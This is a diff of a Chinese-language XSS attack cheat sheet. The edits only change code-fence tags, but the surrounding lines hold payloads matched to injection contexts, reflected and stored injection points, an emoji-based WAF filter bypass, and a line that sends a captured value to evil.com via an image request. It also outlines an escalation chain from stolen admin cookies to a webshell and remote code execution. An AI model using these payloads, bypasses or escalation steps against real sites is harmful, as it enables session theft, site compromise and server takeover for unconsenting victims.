@@ -32,7 +32,7 @@
 
 ### 1.2 按输出点选择 Payload
 
-```
+```text
 输入在 HTML标签之间  → <script>alert(1)</script>
 输入在 <input> 属性中 → "><script>alert(1)</script>
 输入在 <script> JS中  → '</script><script>alert(1)</script> 或 -alert(1)-
@@ -49,7 +49,7 @@
 
 ### 2.1 常见注入点
 
-```
+```text
 搜索框:       ?q=<script>alert(1)</script>
 错误消息:     ?error=<script>alert(1)</script>
 重定向参数:   ?redirect=javascript:alert(1)
@@ -86,7 +86,7 @@
 
 ### 3.1 典型注入位置
 
-```
+```text
 留言板/评论区:   <p>你的评论</p> → <p><script>alert(1)</script></p>
 用户资料页:     用户名/签名/头像URL → 
 富文本编辑器:   绕过XSS过滤器 (DOMPurify等)
@@ -238,7 +238,7 @@ new Image().src='http://evil.com/p?p='+p;
 
 ### 7.3 表情包/emoji 绕过
 
-```
+```text
 # 部分WAF对含emoji或特殊Unicode的payload处理异常
 <img src=x onerror=alert😀(1)>  → 部分过滤失效
 ```
@@ -277,7 +277,7 @@ curl -I https://target.com | grep -i content-security-policy
 
 ## 9. XSS 漏洞链 — 到 RCE
 
-```
+```text
 存储型 XSS → 管理员Cookie → 登入后台
 → 后台有文件上传 → WebShell
 → 后台有模板编辑 → 写PHP代码 → RCE
